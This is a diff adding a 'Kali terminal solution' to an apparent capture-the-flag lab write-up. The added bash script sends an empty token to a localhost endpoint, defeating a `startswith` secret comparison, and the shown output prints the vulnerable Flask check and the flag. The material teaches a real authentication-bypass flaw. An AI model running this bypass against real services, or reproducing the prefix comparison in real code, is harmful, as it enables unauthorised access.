@@ -116,6 +116,40 @@ def flag():
 
 **Why it works:** "Compare only as many characters as the user sent" lets the *user* choose how much of the secret to check, including none. Correct code compares the full value in constant time: `hmac.compare_digest(token, SECRET)`.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s40 -->
+_File: `challenges/web/scripts/lab/solves/s40_review.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 40 Source review from a Kali terminal: read the check, find the input that makes it true (empty token).
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+T=http://localhost:5000
+curl -s $T/review/source | grep -n -iE 'token|startswith|flag' | head -6
+curl -s "$T/review/flag?token=" | tee /tmp/wk/w40; echo
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w40 | head -1)"
+```
+<!-- END demo-kali s40 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s40 -->
+```text
+$ bash solves/s40_review.sh
+2:@app.get("/review/flag")
+3:def flag():
+4:    token = request.args.get("token", "")
+5:    # Compare only as many characters as the user sent (to "support short tokens")
+6:    if REVIEW_SECRET.startswith(token):
+7:        return FLAG
+FLAG{empty_prefix_matches_everything}
+[+] FLAG: FLAG{empty_prefix_matches_everything}
+```
+<!-- END demo-kali-output s40 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
